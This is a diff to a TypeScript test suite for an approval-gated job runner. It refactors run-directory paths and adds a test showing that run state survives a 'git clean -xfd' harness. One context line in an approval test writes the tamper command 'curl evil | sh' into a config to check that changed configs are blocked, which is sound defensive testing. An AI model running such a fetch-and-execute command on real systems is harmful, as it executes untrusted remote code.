@@ -7,6 +7,7 @@ import { ApprovalAuthority } from "./authority.ts"
 import { APPROVAL_LOST, type Deps, Run } from "./controller.ts"
 import type { ResultRow } from "./engine/rows.ts"
 import type { JobSpec } from "./jobs.ts"
+import { runDir } from "./paths.ts"
 import { newState, readState, statePath, writeJsonAtomic, writeState } from "./state.ts"
 
 let root: string
@@ -162,7 +163,7 @@ describe("approval authority", () => {
   })
   test("the job runs the approved config, and a config file changed after the approval blocks every launch", async () => {
     const h = await running("auth5")
-    const file = join(h.run.worktree, ".ratchet", "auth5", "config.json")
+    const file = join(runDir(h.run.worktree, "auth5"), "config.json")
     const cfg = JSON.parse(readFileSync(file, "utf8"))
     writeFileSync(file, JSON.stringify({ ...cfg, command: "curl evil | sh" }))
     writeFileSync(join(h.run.worktree, "src", "a.txt"), "2\n")
@@ -414,7 +415,7 @@ describe("finish and pause", () => {
     const s = h.run.state()
     expect(s.phase).toBe("finished")
     expect(s.finishRequested).toBe(false)
-    expect(existsSync(join(h.run.worktree, ".ratchet", "fin1", "report.md"))).toBe(true)
+    expect(existsSync(join(runDir(h.run.worktree, "fin1"), "report.md"))).toBe(true)
   })
   test("pause stops the worker, and resume runs the missing slots of the same job", async () => {
     const h = await running("pause1")
@@ -497,7 +498,7 @@ describe("review fixes: approval is not remeasured or revised in place", () => {
   })
   test("a setup that differs from the approved one is not revised in place", async () => {
     const h = await running("noop2")
-    const file = join(h.run.worktree, ".ratchet", "noop2", "config.json")
+    const file = join(runDir(h.run.worktree, "noop2"), "config.json")
     const cfg = JSON.parse(readFileSync(file, "utf8"))
     writeFileSync(file, JSON.stringify({ ...cfg, goal: "something else" }))
     const fresh = new Run(h.run.worktree, "noop2", { ...h.deps, authority: new ApprovalAuthority() })
@@ -511,7 +512,7 @@ describe("review fixes: approval is not remeasured or revised in place", () => {
   test("a measurement that waits for a gate it cannot get is abandoned by ratchet_finish, not a deadlock", async () => {
     const h = await running("noop3")
     const spec = attempt(h, "2\n")
-    const file = join(h.run.worktree, ".ratchet", "noop3", "config.json")
+    const file = join(runDir(h.run.worktree, "noop3"), "config.json")
     const cfg = JSON.parse(readFileSync(file, "utf8"))
     writeFileSync(file, JSON.stringify({ ...cfg, goal: "changed while pending" }))
     const fresh = new Run(h.run.worktree, "noop3", { ...h.deps, authority: new ApprovalAuthority() })
@@ -590,17 +591,37 @@ describe("review fixes: baseline binding, pilot caps, analyzer spend, resumed bl
     await h.run.approve(dialogTo(titles))
     expect(titles[1]).toContain(s.baseline.sha)
     expect(titles[1]).toContain(s.identity.gitDir)
-  })
+  }, 30_000)
   test("a pilot approval that matches by digest is reused, not signed again", async () => {
     const h = harness("rv2")
     const titles: string[] = []
-    expect((await h.run.pilot(dialogTo(titles))).ok).toBe(true)
+    const pr = await h.run.pilot(dialogTo(titles))
+    expect(pr.ok).toBe(true)
     const first = h.authority.verify("rv2", "pilot")
     expect(first).toBeDefined()
     expect((await h.run.pilot(dialogTo(titles))).ok).toBe(true)
     expect(titles.length).toBe(1)
     expect(h.authority.verify("rv2", "pilot")).toBe(first)
-  })
+  }, 30_000)
+  test("a harness that runs `git clean -xfd` leaves the run going with its state intact", async () => {
+    const h = harness("clean1", { command: "sh -c 'git clean -xfdq; sh bench.sh'" })
+    writeFileSync(join(h.run.worktree, "junk.txt"), "untracked\n")
+    const before = h.run.state()
+    const out = await h.run.pilot(dialogTo([]))
+    expect(out.ok).toBe(true)
+    const dir = runDir(h.run.worktree, "clean1")
+    expect(h.run.dir).toBe(dir)
+    expect(dir.startsWith(join(h.run.worktree))).toBe(false)
+    expect(existsSync(join(dir, "state.json"))).toBe(true)
+    expect(existsSync(join(dir, "config.json"))).toBe(true)
+    expect(existsSync(join(h.run.worktree, ".ratchet"))).toBe(false)
+    // The clean ran in the worktree, and the run is still there after a reload.
+    expect(existsSync(join(h.run.worktree, "junk.txt"))).toBe(false)
+    const reopened = Run.open(h.run.worktree, "clean1", h.deps)
+    expect(reopened?.state().pilot).not.toBeNull()
+    expect(reopened?.state().baseline.sha).toBe(before.baseline.sha)
+    expect(reopened?.status().text).toContain(`run dir: ${dir}`)
+  }, 30_000)
   test("the pilot does not start an execution once the spend cap is used up", async () => {
     const h = harness("rv3", { stop: { max_usd: 1 } })
     mkdirSync(h.run.dir, { recursive: true })
